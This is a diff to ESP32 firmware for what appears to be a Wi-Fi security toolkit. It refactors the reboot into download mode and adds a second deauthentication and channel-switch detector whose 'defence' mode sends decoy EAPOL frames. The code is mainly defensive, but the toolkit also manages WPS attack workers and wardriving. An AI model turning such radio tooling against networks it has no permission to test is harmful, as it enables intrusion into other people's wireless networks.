+    return janos_wps_runtime_wait_quarantined_download(timeout_ms);
+}
+
+static int download_stop_all(void *context)
+{
+    (void)context;
+    return cmd_stop(0, NULL);
+}
+
+static void download_stop_wifi(void *context)
+{
+    (void)context;
+    (void)esp_wifi_stop();
     vTaskDelay(pdMS_TO_TICKS(50));
+}
 
-    // Force next boot into the ROM download (serial flashing) mode
+static void download_drain_uart(void *context)
+{
+    (void)context;
+#if HAS_RTC_CNTL_REG && defined(RTC_CNTL_OPTION1_REG) && defined(RTC_CNTL_FORCE_DOWNLOAD_BOOT)
+    MY_LOG_INFO(TAG, "Rebooting into download mode. Connect via UART/USB-UART bridge to flash.");
+#elif HAS_LP_AON_REG && defined(LP_AON_SYS_CFG_REG) && defined(LP_AON_FORCE_DOWNLOAD_BOOT) && defined(LP_AON_FORCE_DOWNLOAD_BOOT_S) && defined(LP_AON_FORCE_DOWNLOAD_BOOT_M)
+    MY_LOG_INFO(TAG, "Rebooting into download mode (LP AON). Connect via UART/USB-UART bridge to flash.");
+#else
+    return;
+#endif
+    fflush(stdout);
+    vTaskDelay(pdMS_TO_TICKS(50));
+}
+
+static bool download_arm_rom(void *context)
+{
+    download_rom_context_t *rom = context;
+#if HAS_RTC_CNTL_REG && defined(RTC_CNTL_OPTION1_REG) && defined(RTC_CNTL_FORCE_DOWNLOAD_BOOT)
+    rom->original_boot_option = REG_READ(RTC_CNTL_OPTION1_REG);
     REG_WRITE(RTC_CNTL_OPTION1_REG, RTC_CNTL_FORCE_DOWNLOAD_BOOT);
 #if defined(RTC_CNTL_SW_CPU_STALL_REG)
     REG_WRITE(RTC_CNTL_SW_CPU_STALL_REG, 0);
 #endif
-    MY_LOG_INFO(TAG, "Rebooting into download mode. Connect via UART/USB-UART bridge to flash.");
-    esp_rom_software_reset_system();
-
-    // Should never reach here
-    return 0;
+    return true;
 #elif HAS_LP_AON_REG && defined(LP_AON_SYS_CFG_REG) && defined(LP_AON_FORCE_DOWNLOAD_BOOT) && defined(LP_AON_FORCE_DOWNLOAD_BOOT_S) && defined(LP_AON_FORCE_DOWNLOAD_BOOT_M)
-    MY_LOG_INFO(TAG, "Preparing to enter UART/USB download mode (LP AON). Stopping tasks...");
-    (void)cmd_stop(0, NULL);
-
-    esp_wifi_stop();
-    vTaskDelay(pdMS_TO_TICKS(50));
-
-    // Set LP_AON_FORCE_DOWNLOAD_BOOT to 01 (boot0 download)
-    uint32_t cfg = REG_READ(LP_AON_SYS_CFG_REG);
-    cfg &= ~LP_AON_FORCE_DOWNLOAD_BOOT_M;
-    cfg |= (1U << LP_AON_FORCE_DOWNLOAD_BOOT_S);
-    REG_WRITE(LP_AON_SYS_CFG_REG, cfg);
-
-    MY_LOG_INFO(TAG, "Rebooting into download mode (LP AON). Connect via UART/USB-UART bridge to flash.");
-    esp_rom_software_reset_system();
-    return 0;
+    rom->original_boot_option = REG_READ(LP_AON_SYS_CFG_REG);
+    uint32_t download_cfg =
+        (rom->original_boot_option & ~LP_AON_FORCE_DOWNLOAD_BOOT_M) |
+        (1U << LP_AON_FORCE_DOWNLOAD_BOOT_S);
+    REG_WRITE(LP_AON_SYS_CFG_REG, download_cfg);
+    return true;
 #else
-    MY_LOG_INFO(TAG, "Download mode forcing not supported on this target/SDK.");
-    return 1;
+    (void)rom;
+    return false;
 #endif
+}
+
+static void download_restore_rom(void *context)
+{
+    download_rom_context_t *rom = context;
+#if HAS_RTC_CNTL_REG && defined(RTC_CNTL_OPTION1_REG) && defined(RTC_CNTL_FORCE_DOWNLOAD_BOOT)
+    REG_WRITE(RTC_CNTL_OPTION1_REG, rom->original_boot_option);
+#elif HAS_LP_AON_REG && defined(LP_AON_SYS_CFG_REG) && defined(LP_AON_FORCE_DOWNLOAD_BOOT) && defined(LP_AON_FORCE_DOWNLOAD_BOOT_S) && defined(LP_AON_FORCE_DOWNLOAD_BOOT_M)
+    REG_WRITE(LP_AON_SYS_CFG_REG, rom->original_boot_option);
+#else
+    (void)rom;
+#endif
+}
+
+static bool download_terminal_wipe(void *context)
+{
+    (void)context;
+    return janos_wps_runtime_terminal_wipe_quarantined();
+}
+
+static void download_reset_rom(void *context)
+{
+    (void)context;
+    esp_rom_software_reset_system();
+}
+
+static int cmd_download(int argc, char **argv)
+{
+    (void)argc;
+    (void)argv;
+    download_rom_context_t rom = {0};
+    const janos_download_flow_ops_t ops = {
+        .context = &rom,
+#if (HAS_RTC_CNTL_REG && defined(RTC_CNTL_OPTION1_REG) && defined(RTC_CNTL_FORCE_DOWNLOAD_BOOT)) || \
+    (HAS_LP_AON_REG && defined(LP_AON_SYS_CFG_REG) && defined(LP_AON_FORCE_DOWNLOAD_BOOT) && defined(LP_AON_FORCE_DOWNLOAD_BOOT_S) && defined(LP_AON_FORCE_DOWNLOAD_BOOT_M))
+        .rom_supported = true,
+#else
+        .rom_supported = false,
+#endif
+        .wait_wps_quarantined = download_wait_wps,
+        .stop_all = download_stop_all,
+        .stop_wifi = download_stop_wifi,
+        .drain_uart = download_drain_uart,
+        .arm_rom = download_arm_rom,
+        .restore_rom = download_restore_rom,
+        .terminal_wipe = download_terminal_wipe,
+        .reset_rom = download_reset_rom,
+    };
+    janos_download_result_t result = janos_download_flow_run(
+        janos_radio_lease_snapshot(&janos_radio_lease), &ops, 5000U);
+    switch (result) {
+    case JANOS_DOWNLOAD_UNSUPPORTED:
+        MY_LOG_INFO(TAG, "Download mode forcing not supported on this target/SDK.");
+        break;
+    case JANOS_DOWNLOAD_WPS_NOT_QUIESCENT:
+        MY_LOG_INFO(TAG, "Download refused: quarantined WPS worker not quiescent");
+        break;
+    case JANOS_DOWNLOAD_WIPE_FAILED:
+        MY_LOG_INFO(TAG, "Download refused: quarantined WPS buffers not safely wiped");
+        break;
+    case JANOS_DOWNLOAD_RESET_RETURNED:
+        MY_LOG_INFO(TAG, "Download reset returned unexpectedly");
+        break;
+    case JANOS_DOWNLOAD_REFUSED_OWNER:
+        MY_LOG_INFO(TAG, "Download refused: radio owner changed");
+        break;
+    case JANOS_DOWNLOAD_INVALID_HOOKS:
+    case JANOS_DOWNLOAD_ARM_FAILED:
+        MY_LOG_INFO(TAG, "Download refused: ROM reset preparation failed");
+        break;
+    case JANOS_DOWNLOAD_STOP_FAILED:
+        break; /* cmd_stop already reported the reason. */
+    }
+    return 1;
 }
 
 static int cmd_reboot(int argc, char **argv)
@@ -21391,9 +22306,22 @@ static int janos_console_cmd_dispatch(void *context, int argc, char **argv)
      * handlers, including stop/join and channel diagnostics, run unlocked. */
     xSemaphoreTakeRecursive(janos_command_mutex, portMAX_DELAY);
     bool wps_command = janos_wps_command_family_name(cmd_context->command);
+    bool defence_command =
+        strcmp(cmd_context->command, "deauth_detector_v2") == 0;
+    if (defence_command) {
+        defence_command = false;
+        for (int i = 1; i < argc; ++i) {
+            if (argv[i] && strcmp(argv[i], "defence") == 0) {
+                defence_command = true;
+                break;
+            }
+        }
+    }
+    const char *admission_subcommand = defence_command ? "defence" :
+        (argc > 1 ? argv[1] : NULL);
     janos_console_admission_token_t token = {0};
     janos_console_admission_result_t admission = janos_console_admission_begin(
-        &janos_radio_lease, cmd_context->command, argc > 1 ? argv[1] : NULL,
+        &janos_radio_lease, cmd_context->command, admission_subcommand,
         janos_commands_inflight, wifi_analyzer_busy(), &token);
     if (admission != JANOS_CONSOLE_ADMIT) {
         xSemaphoreGiveRecursive(janos_command_mutex);
@@ -22200,19 +23128,8 @@ static int cmd_gps_set(int argc, char **argv) {
     }
 
     gps_module_t selected = current_gps_module;
-    if (strcasecmp(argv[1], "m5") == 0 || strcasecmp(argv[1], "m5stack") == 0 || strcasecmp(argv[1], "m5stackgps1.1") == 0 || strcasecmp(argv[1], "m5stackgpsv11") == 0) {
-        selected = GPS_MODULE_M5STACK_GPS_V11;
-    } else if (strcasecmp(argv[1], "atgm") == 0 || strcasecmp(argv[1], "atgm336h") == 0) {
-        selected = GPS_MODULE_ATGM336H;
-    } else if (strcasecmp(argv[1], "external") == 0 || strcasecmp(argv[1], "ext") == 0 ||
-               strcasecmp(argv[1], "usb") == 0 || strcasecmp(argv[1], "tab") == 0 ||
-               strcasecmp(argv[1], "tab5") == 0) {
-        selected = GPS_MODULE_EXTERNAL;
-    } else if (strcasecmp(argv[1], "cap") == 0 || strcasecmp(argv[1], "external_cap") == 0 ||
-               strcasecmp(argv[1], "lora_cap") == 0 || strcasecmp(argv[1], "adv_cap") == 0) {
-        selected = GPS_MODULE_EXTERNAL_CAP;
-    } else {
-        MY_LOG_INFO(TAG, "Unknown module '%s'. Use 'm5', 'atgm', 'external' (usb alias) or 'cap'.", argv[1]);
+    if (!gps_module_parse(argv[1], &selected)) {
+        MY_LOG_INFO(TAG, "Unknown module '%s'. Use 'm5', 'atgm', 'external' (usb alias), 'cap' or 'rf_cap'.", argv[1]);
         return 1;
     }
 
@@ -22768,7 +23685,8 @@ static int cmd_start_wardrive(int argc, char **argv) {
             return 1;
         }
         MY_LOG_INFO(TAG, "GPS UART initialized on pins %d (TX) and %d (RX) at %d baud",
-                    GPS_TX_PIN, GPS_RX_PIN, wardrive_baud);
+                    gps_get_uart_tx_pin(current_gps_module),
+                    gps_get_uart_rx_pin(current_gps_module), wardrive_baud);
     } else {
         MY_LOG_INFO(TAG, "Using external GPS feed. Provide fixes via '%s'.",
                     gps_external_position_command_name(current_gps_module));
@@ -27319,12 +28237,21 @@ static void register_commands(void)
 
     const esp_console_cmd_t deauth_detector_cmd = {
         .command = "deauth_detector",
-        .help = "Detect deauth frames. No args: scan+all channels. With indices: selected channels only",
-        .hint = "[index1 index2 ...]",
+        .help = "Observe deauth and CSA/ECSA. Bare indices select channels; --only indices watch exact scan BSSIDs",
+        .hint = "[index1 index2 ... | --only index1 index2 ...]",
         .func = &cmd_deauth_detector,
         .argtable = NULL
     };
     ESP_ERROR_CHECK(esp_console_cmd_register(&deauth_detector_cmd));
+
+    const esp_console_cmd_t deauth_detector_v2_cmd = {
+        .command = "deauth_detector_v2",
+        .help = "V2 passive/trace monitor emitting deauth_v2; defence sends bounded decoy EAPOL only for fresh --only selected WPA2 BSSIDs; pmkid-decoy is experimental",
+        .hint = "[index1 index2 ... | --only index1 index2 ...] [trace] [defence [pmkid-decoy]]",
+        .func = &cmd_deauth_detector_v2,
+        .argtable = NULL
+    };
+    ESP_ERROR_CHECK(esp_console_cmd_register(&deauth_detector_v2_cmd));
 
     const esp_console_cmd_t select_cmd = {
         .command = "select_networks",
@@ -27544,8 +28471,8 @@ static void register_commands(void)
 
     const esp_console_cmd_t gps_set_cmd = {
         .command = "gps_set",
-        .help = "Select GPS module: gps_set <m5|atgm|external|cap> (usb alias for external)",
-        .hint = "<m5|atgm|external|cap>",
+        .help = "Select GPS module: gps_set <m5|atgm|external|cap|rf_cap> (usb alias for external)",
+        .hint = "<m5|atgm|external|cap|rf_cap>",
         .func = &cmd_gps_set,
         .argtable = NULL
     };
@@ -28247,6 +29174,8 @@ void app_main(void) {
     // heap_caps_print_heap_info(MALLOC_CAP_DEFAULT);
 
     printf("\n\n=== APP_MAIN START (v" JANOS_VERSION ") ===\n");
+    g_scan_results_mutex = xSemaphoreCreateMutexStatic(&g_scan_results_mutex_storage);
+    assert(g_scan_results_mutex != NULL);
     
     // Suppress WiFi internal WARNING logs (phy rate, etc.) - show only errors
     esp_log_level_set("wifi", ESP_LOG_ERROR);
@@ -30621,23 +31550,423 @@ static void sniffer_dog_promiscuous_callback(void *buf, wifi_promiscuous_pkt_typ
 
 // === DEAUTH DETECTOR FUNCTIONS ===
 
-// Helper function to find SSID by BSSID from scan results
-static const char* deauth_detector_find_ssid_by_bssid(const uint8_t *bssid) {
-    for (int i = 0; i < g_scan_count; i++) {
-        if (memcmp(g_scan_results[i].bssid, bssid, 6) == 0) {
-            return (const char*)g_scan_results[i].ssid;
+static void detector_trace_reset_locked(void) {
+    detector_trace_confirming = false;
+    memset(detector_trace_bssid, 0, sizeof(detector_trace_bssid));
+    memset(detector_trace_candidates, 0, sizeof(detector_trace_candidates));
+    detector_trace_candidate_count = 0;
+    detector_trace_hop_index = 0;
+    detector_trace_first_channel = 0;
+    detector_trace_cached_channel = 0;
+    detector_trace_locked_channel = 0;
+    detector_trace_deadline_ms = 0;
+    detector_trace_last_activity_ms = -1;
+}
+
+static void detector_trace_add_candidate_locked(int channel) {
+    if (channel <= 0 || detector_trace_candidate_count >= DETECTOR_TRACE_MAX_CANDIDATES) return;
+    for (size_t i = 0; i < detector_trace_candidate_count; ++i) {
+        if (detector_trace_candidates[i].channel == channel) return;
+    }
+    detector_trace_candidates[detector_trace_candidate_count++].channel = channel;
+}
+
+static void detector_trace_build_candidates_locked(int first_channel) {
+    detector_trace_candidate_count = 0;
+    if (first_channel >= 1 && first_channel <= 14) {
+        int first = first_channel > 2 ? first_channel - 2 : 1;
+        int last = first_channel < 13 ? first_channel + 2 : 14;
+        for (int channel = first; channel <= last; ++channel) {
+            detector_trace_add_candidate_locked(channel);
+        }
+    } else {
+        for (int i = 0; i < dual_band_channels_count; ++i) {
+            if (dual_band_channels[i] != first_channel) continue;
+            if (i > 0 && dual_band_channels[i - 1] > 14) {
+                detector_trace_add_candidate_locked(dual_band_channels[i - 1]);
+            }
+            detector_trace_add_candidate_locked(first_channel);
+            if (i + 1 < dual_band_channels_count && dual_band_channels[i + 1] > 14) {
+                detector_trace_add_candidate_locked(dual_band_channels[i + 1]);
+            }
+            break;
+        }
+        if (!detector_trace_candidate_count) detector_trace_add_candidate_locked(first_channel);
+    }
+    detector_trace_hop_index = 0;
+    for (size_t i = 0; i < detector_trace_candidate_count; ++i) {
+        if (detector_trace_candidates[i].channel == first_channel) {
+            detector_trace_hop_index = (i + 1) % detector_trace_candidate_count;
+            break;
         }
     }
-    return NULL; // Unknown AP
+}
+
+static void detector_trace_record_locked(int channel, int8_t rssi) {
+    for (size_t i = 0; i < detector_trace_candidate_count; ++i) {
+        detector_trace_candidate_t *candidate = &detector_trace_candidates[i];
+        if (candidate->channel != channel) continue;
+        if (candidate->count != UINT16_MAX) {
+            ++candidate->count;
+            candidate->rssi_total += rssi;
+        }
+        return;
+    }
+}
+
+static bool detector_trace_observe_locked(const detector_event_t *event, int64_t now_ms) {
+    if (!detector_trace_confirming) {
+        detector_trace_reset_locked();
+        detector_trace_confirming = true;
+        memcpy(detector_trace_bssid, event->observation.bssid, sizeof(detector_trace_bssid));
+        detector_trace_first_channel = event->legacy_channel;
+        detector_trace_deadline_ms = now_ms + DETECTOR_TRACE_CONFIRM_MS;
+        detector_trace_build_candidates_locked(event->legacy_channel);
+        for (size_t i = 0; i < detector_cache_count; ++i) {
+            if (!memcmp(detector_cache[i].bssid, detector_trace_bssid, 6)) {
+                detector_trace_cached_channel = detector_cache[i].channel;
+                break;
+            }
+        }
+        if (detector_defence_requested && detector_trace_cached_channel > 0) {
+            detector_trace_candidate_count = 0;
+            detector_trace_add_candidate_locked(detector_trace_cached_channel);
+            detector_trace_hop_index = 0;
+            detector_trace_record_locked(detector_trace_cached_channel,
+                                         event->observation.rssi);
+        } else {
+            detector_trace_record_locked(event->legacy_channel,
+                                         event->observation.rssi);
+        }
+        detector_trace_last_activity_ms = now_ms;
+        return true;
+    }
+    if (!memcmp(event->observation.bssid, detector_trace_bssid, 6)) {
+        detector_trace_record_locked(event->legacy_channel, event->observation.rssi);
+        detector_trace_last_activity_ms = now_ms;
+    }
+    return false;
+}
+
+static int detector_trace_choose_channel_locked(void) {
+    size_t best = SIZE_MAX;
+    for (size_t i = 0; i < detector_trace_candidate_count; ++i) {
+        const detector_trace_candidate_t *candidate = &detector_trace_candidates[i];
+        if (!candidate->count) continue;
+        if (best == SIZE_MAX) {
+            best = i;
+            continue;
+        }
+        const detector_trace_candidate_t *current = &detector_trace_candidates[best];
+        if (candidate->count > current->count ||
+            (candidate->count == current->count && candidate->rssi_total > current->rssi_total) ||
+            (candidate->count == current->count && candidate->rssi_total == current->rssi_total &&
+             candidate->channel == detector_trace_cached_channel &&
+             current->channel != detector_trace_cached_channel) ||
+            (candidate->count == current->count && candidate->rssi_total == current->rssi_total &&
+             candidate->channel != detector_trace_cached_channel &&
+             current->channel != detector_trace_cached_channel &&
+             candidate->channel == detector_trace_first_channel)) {
+            best = i;
+        }
+    }
+    return best == SIZE_MAX ? 0 : detector_trace_candidates[best].channel;
+}
+
+static int detector_trace_hop_delay_locked(void) {
+    int delay_ms = sniffer_channel_hop_delay_ms;
+    if (detector_trace_confirming && detector_trace_candidate_count > 1) {
+        int confirmation_delay_ms =
+            DETECTOR_TRACE_CONFIRM_MS / (int)detector_trace_candidate_count;
+        if (confirmation_delay_ms < 50) confirmation_delay_ms = 50;
+        if (confirmation_delay_ms < delay_ms) delay_ms = confirmation_delay_ms;
+    }
+    return delay_ms;
+}
+
+static void detector_trace_finish_if_due(void) {
+    int64_t now_ms = esp_timer_get_time() / 1000;
+    int channel = 0;
+    uint32_t generation = 0;
+    portENTER_CRITICAL(&detector_event_lock);
+    if (detector_accepting && deauth_detector_active && detector_trace_requested &&
+        !detector_trace_locked && detector_trace_confirming &&
+        now_ms >= detector_trace_deadline_ms) {
+        channel = detector_trace_choose_channel_locked();
+        generation = detector_generation;
+        detector_trace_confirming = false;
+    }
+    portEXIT_CRITICAL(&detector_event_lock);
+    if (!channel) return;
+
+    esp_err_t tune = esp_wifi_set_channel(channel, WIFI_SECOND_CHAN_NONE);
+    bool locked = false;
+    bool report_failure = false;
+    bool abort_defence_confirmation = false;
+    portENTER_CRITICAL(&detector_event_lock);
+    if (detector_accepting && deauth_detector_active &&
+        detector_generation == generation && detector_trace_requested &&
+        !detector_trace_locked) {
+        if (tune == ESP_OK) {
+            detector_trace_locked = true;
+            detector_trace_locked_channel = channel;
+            deauth_detector_current_channel = channel;
+            locked = true;
+        } else if (now_ms - detector_trace_last_failure_ms >= 2000) {
+            detector_trace_last_failure_ms = now_ms;
+            report_failure = true;
+        }
+        if (tune != ESP_OK && detector_defence_requested) {
+            abort_defence_confirmation = true;
+        }
+    }
+    portEXIT_CRITICAL(&detector_event_lock);
+    if (locked) {
+        (void)deauth_defence_runtime_confirm(
+            &detector_defence_runtime, detector_trace_bssid,
+            (uint8_t)channel);
+        MY_LOG_INFO(TAG, "[DETECTOR_TRACE] locked_channel=%d", channel);
+    } else if (report_failure) {
+        MY_LOG_INFO(TAG, "[DETECTOR_TRACE] lock_failed_channel=%d error=%s",
+                    channel, esp_err_to_name(tune));
+    }
+    if (abort_defence_confirmation) {
+        (void)deauth_defence_runtime_abort_confirmation(
+            &detector_defence_runtime);
+    }
+}
+
+static void detector_trace_release_if_idle(void) {
+    int64_t now_ms = esp_timer_get_time() / 1000;
+    int channel = 0;
+    bool released = false;
+    portENTER_CRITICAL(&detector_event_lock);
+    if (detector_accepting && deauth_detector_active && detector_trace_requested &&
+        detector_trace_locked && detector_trace_last_activity_ms >= 0 &&
+        now_ms - detector_trace_last_activity_ms >= DETECTOR_TRACE_IDLE_RELEASE_MS) {
+        channel = detector_trace_locked_channel > 0
+                      ? detector_trace_locked_channel
+                      : deauth_detector_current_channel;
+        detector_trace_locked = false;
+        detector_trace_reset_locked();
+        deauth_detector_last_channel_hop = 0;
+        released = true;
+    }
+    portEXIT_CRITICAL(&detector_event_lock);
+    if (released) {
+        MY_LOG_INFO(TAG,
+                    "[DETECTOR_TRACE] released_channel=%d reason=idle idle_ms=%d",
+                    channel, DETECTOR_TRACE_IDLE_RELEASE_MS);
+        MY_LOG_INFO(TAG, "[DETECTOR_TRACE] armed");
+    }
+}
+
+// No callback-owned allocation is ever freed. Generation checks discard late callbacks.
+static void deauth_detector_reset_events(void) {
+    portENTER_CRITICAL(&detector_event_lock);
+    ++detector_generation;
+    detector_event_head = detector_event_count = detector_cache_count = 0;
+    detector_dropped = 0;
+    detector_dropped_total = 0;
+    detector_details_mode = false;
+    detector_details_announced = false;
+    detector_trace_requested = false;
+    detector_trace_locked = false;
+    detector_defence_requested = false;
+    pmkid_probe_reset(&detector_pmkid_probe);
+    detector_trace_last_failure_ms = -2000;
+    detector_trace_reset_locked();
+    memset(&detector_watch_filter, 0, sizeof(detector_watch_filter));
+    detector_watch_enabled = false;
+    memset(&detector_csa_rate, 0, sizeof(detector_csa_rate));
+    detector_accepting = true;
+    portEXIT_CRITICAL(&detector_event_lock);
+    dd_oled_count = 0;
+    dd_oled_dirty = false;
+}
+
+static void deauth_detector_close_events(void) {
+    portENTER_CRITICAL(&detector_event_lock);
+    detector_accepting = false;
+    ++detector_generation;
+    detector_event_head = detector_event_count = 0;
+    detector_details_mode = false;
+    detector_details_announced = false;
+    detector_trace_requested = false;
+    detector_trace_locked = false;
+    detector_defence_requested = false;
+    pmkid_probe_reset(&detector_pmkid_probe);
+    detector_trace_last_failure_ms = -2000;
+    detector_trace_reset_locked();
+    memset(&detector_watch_filter, 0, sizeof(detector_watch_filter));
+    detector_watch_enabled = false;
+    portEXIT_CRITICAL(&detector_event_lock);
+}
+
+static bool detector_defence_process_event(const detector_event_t *event) {
+    detector_defence_runtime.observation_log_suppressed = false;
+    if (!event || !detector_defence_requested ||
+        !detector_defence_runtime.started) return false;
+
+    deauth_defence_runtime_observation_t observation = {
+        .generation = event->generation,
+        .channel = (uint8_t)event->legacy_channel,
+        .rx_us = event->rx_us,
+    };
+    memcpy(observation.bssid, event->observation.bssid, 6U);
+    switch (event->kind) {
+        case DETECTOR_EVENT_DEAUTH:
+            // A protected unicast body cannot be interpreted as a reason code.
+            if ((event->deauth_prefix[1] & 0x40U) != 0U &&
+                (event->deauth_prefix[4] & 0x01U) == 0U) return false;
+            observation.trigger = DEF_TRIG_DEAUTH;
+            break;
+        case DETECTOR_EVENT_DISASSOC:
+            if ((event->management_prefix[1] & 0x40U) != 0U &&
+                (event->management_prefix[4] & 0x01U) == 0U) return false;
+            observation.trigger = DEF_TRIG_DISASSOC;
+            break;
+        case DETECTOR_EVENT_CSA:
+            observation.trigger = DEF_TRIG_CSA;
+            break;
+        case DETECTOR_EVENT_AUTH:
+        case DETECTOR_EVENT_ASSOC:
+        case DETECTOR_EVENT_REASSOC: {
+            uint8_t bssid[6], sta[6];
+            pmkid_probe_result_t result = pmkid_probe_observe(
+                &detector_pmkid_probe, event->management_prefix,
+                event->management_length, (uint8_t)event->legacy_channel,
+                event->rx_us, bssid, sta);
+            if (result != PMKID_PROBE_ASSOC_SEQUENCE) return false;
+            observation.trigger = DEF_TRIG_PMKID_PROBE;
+            memcpy(observation.bssid, bssid, sizeof(observation.bssid));
+            memcpy(observation.sta, sta, sizeof(observation.sta));
+            break;
+        }
+        default:
+            return false;
+    }
+    if (!deauth_defence_runtime_process(&detector_defence_runtime,
+                                        &observation)) return false;
+    return detector_defence_runtime.response_activity;
+}
+
+static void deauth_detector_process_events(void) {
+    // Bounded batch: callback arrivals cannot keep this task from channel hopping/stopping.
+    for (size_t i = 0; i < DETECTOR_EVENT_CAPACITY; ++i) {
+        detector_event_t event;
+        bool details = false;
+        bool trace_session = false;
+        uint32_t generation;
+        portENTER_CRITICAL(&detector_event_lock);
+        if (!detector_accepting || !detector_event_count ||
+            (detector_details_mode && !detector_details_announced)) {
+            portEXIT_CRITICAL(&detector_event_lock);
+            break;
+        }
+        event = detector_events[detector_event_head];
+        generation = detector_generation;
+        detector_event_head = (detector_event_head + 1) % DETECTOR_EVENT_CAPACITY;
+        --detector_event_count;
+        details = detector_details_mode;
+        trace_session = detector_trace_requested;
+        portEXIT_CRITICAL(&detector_event_lock);
+        const csa_event_t *e = &event.observation;
+        bool defence_activity = detector_defence_process_event(&event);
+        bool suppress_active_log = detector_defence_requested &&
+            detector_defence_runtime.observation_log_suppressed;
+        if (event.is_csa) {
+            char line[CSA_LINE_SIZE];
+            if (csa_format_line(e, line, sizeof(line))) MY_LOG_INFO(TAG, "%s", line);
+            // An observed channel announcement does not establish an attack.
+        }
+        bool active_defence = detector_defence_requested &&
+                              detector_defence_runtime.started;
+        if (trace_session && (active_defence ? defence_activity :
+                                              event.kind == DETECTOR_EVENT_DEAUTH)) {
+            bool confirming_started = false;
+            int64_t now_ms = esp_timer_get_time() / 1000;
+            portENTER_CRITICAL(&detector_event_lock);
+            if (detector_accepting && deauth_detector_active &&
+                detector_generation == generation && detector_trace_requested) {
+                if (detector_trace_locked) {
+                    if (!memcmp(event.observation.bssid, detector_trace_bssid, 6))
+                        detector_trace_last_activity_ms = now_ms;
+                } else {
+                    confirming_started = detector_trace_observe_locked(&event, now_ms);
+                }
+            }
+            portEXIT_CRITICAL(&detector_event_lock);
+            if (confirming_started) {
+                MY_LOG_INFO(TAG,
+                            "[DETECTOR_TRACE] confirming_bssid=%02X:%02X:%02X:%02X:%02X:%02X first_channel=%d window_ms=%d",
+                            e->bssid[0], e->bssid[1], e->bssid[2], e->bssid[3], e->bssid[4], e->bssid[5],
+                            event.legacy_channel, DETECTOR_TRACE_CONFIRM_MS);
+            }
+        }
+        // Active Defence management observations are consumed by the worker.
+        // They never impersonate legacy/passive deauthentication output.
+        if (event.kind != DETECTOR_EVENT_DEAUTH) continue;
+        led_status_notify_event(LED_STATUS_EVENT_THREAT);
+        snprintf((char *)dd_oled_ssid, sizeof(dd_oled_ssid), "%.21s", event.legacy_ssid);
+        snprintf((char *)dd_oled_bssid, sizeof(dd_oled_bssid), "%02X:%02X:%02X:%02X:%02X:%02X",
+                 e->bssid[0], e->bssid[1], e->bssid[2], e->bssid[3], e->bssid[4], e->bssid[5]);
+        dd_oled_ch = event.legacy_channel;
+        dd_oled_rssi = e->rssi;
+        ++dd_oled_count;
+        dd_oled_dirty = true;
+        if (suppress_active_log) continue;
+        if (details) {
+            char ssid[33];
+            char bssid[18], tx[18], da[18], reason_text[6], line[256];
+            const uint8_t *frame = event.deauth_prefix;
+            detector_details_safe_ssid(ssid, event.legacy_ssid);
+            snprintf(bssid, sizeof(bssid), "%02X:%02X:%02X:%02X:%02X:%02X",
+                     frame[16], frame[17], frame[18], frame[19], frame[20], frame[21]);
+            snprintf(tx, sizeof(tx), "%02X:%02X:%02X:%02X:%02X:%02X",
+                     frame[10], frame[11], frame[12], frame[13], frame[14], frame[15]);
+            snprintf(da, sizeof(da), "%02X:%02X:%02X:%02X:%02X:%02X",
+                     frame[4], frame[5], frame[6], frame[7], frame[8], frame[9]);
+            unsigned reason = (unsigned)frame[24] | ((unsigned)frame[25] << 8);
+            if ((frame[1] & 0x40U) && !(frame[4] & 0x01U)) {
+                // PMF encrypts the unicast frame body; these bytes are not a reason code.
+                strcpy(reason_text, "-");
+            } else {
+                snprintf(reason_text, sizeof(reason_text), "%u", reason);
+            }
+            int written = snprintf(line, sizeof(line),
+                                   "[DEAUTH_V2] CH: %d | BSSID: %s | TX: %s | DA: %s | RSSI: %d | REASON: %s | SSID: %s",
+                                   event.legacy_channel, bssid, tx, da, (int)e->rssi, reason_text, ssid);
+            if (written >= 0 && (size_t)written < sizeof(line)) MY_LOG_INFO(TAG, "%s", line);
+        } else {
+            MY_LOG_INFO(TAG, "[DEAUTH] CH: %d | AP: %s (%02X:%02X:%02X:%02X:%02X:%02X) | RSSI: %d",
+                        event.legacy_channel, event.legacy_ssid,
+                        e->bssid[0], e->bssid[1], e->bssid[2], e->bssid[3], e->bssid[4], e->bssid[5], (int)e->rssi);
+        }
+    }
+    detector_trace_finish_if_due();
+    (void)deauth_defence_runtime_poll_idle(&detector_defence_runtime);
+    detector_trace_release_if_idle();
 }
 
 static void deauth_detector_channel_hop(void) {
     if (!deauth_detector_active) {
         return;
     }
-    
-    // Check if we're in selected channels mode
-    if (deauth_detector_selected_mode && deauth_detector_selected_channels_count > 0) {
+    int trace_channel = 0;
+    portENTER_CRITICAL(&detector_event_lock);
+    bool trace_locked = detector_trace_locked;
+    if (!trace_locked && detector_trace_confirming && detector_trace_candidate_count) {
+        trace_channel = detector_trace_candidates[detector_trace_hop_index].channel;
+        detector_trace_hop_index =
+            (detector_trace_hop_index + 1) % detector_trace_candidate_count;
+    }
+    portEXIT_CRITICAL(&detector_event_lock);
+    if (trace_locked) return;
+    if (trace_channel) {
+        deauth_detector_current_channel = trace_channel;
+    } else if (deauth_detector_selected_mode && deauth_detector_selected_channels_count > 0) {
+        // Check if we're in selected channels mode
         // Use selected channels only
         deauth_detector_current_channel = deauth_detector_selected_channels[deauth_detector_channel_index];
         
@@ -30655,7 +31984,16 @@ static void deauth_detector_channel_hop(void) {
         }
     }
     
-    esp_wifi_set_channel(deauth_detector_current_channel, WIFI_SECOND_CHAN_NONE);
+    esp_err_t result = esp_wifi_set_channel(deauth_detector_current_channel, WIFI_SECOND_CHAN_NONE);
+    if (result != ESP_OK) {
+        // At most one notice per two seconds; failed tuning never changes reported CSA RX.
+        static int64_t last_notice_ms = -2000;
+        int64_t now_ms = esp_timer_get_time() / 1000;
+        if (now_ms - last_notice_ms >= 2000) {
+            MY_LOG_INFO(TAG, "Detector channel %d unavailable: %s", deauth_detector_current_channel, esp_err_to_name(result));
+            last_notice_ms = now_ms;
+        }
+    }
     deauth_detector_last_channel_hop = esp_timer_get_time() / 1000;
 }
 
@@ -30665,17 +32003,36 @@ static void deauth_detector_task(void *pvParameters) {
     
     log_memory_info("deauth_detector_task");
     int64_t dd_oled_last_us = 0;
+    int64_t overflow_last_ms = 0;
     
     while (deauth_detector_active) {
-        vTaskDelay(pdMS_TO_TICKS(50)); // Check every 50ms
+        // RX wakes the detector immediately; timeout retains hopping/idle duties.
+        (void)ulTaskNotifyTake(pdTRUE, pdMS_TO_TICKS(50));
         
         if (!deauth_detector_active) {
             continue;
         }
         
+        deauth_detector_process_events();
+        int64_t overflow_now_ms = esp_timer_get_time() / 1000;
+        if (overflow_now_ms - overflow_last_ms >= 2000) {
+            portENTER_CRITICAL(&detector_event_lock);
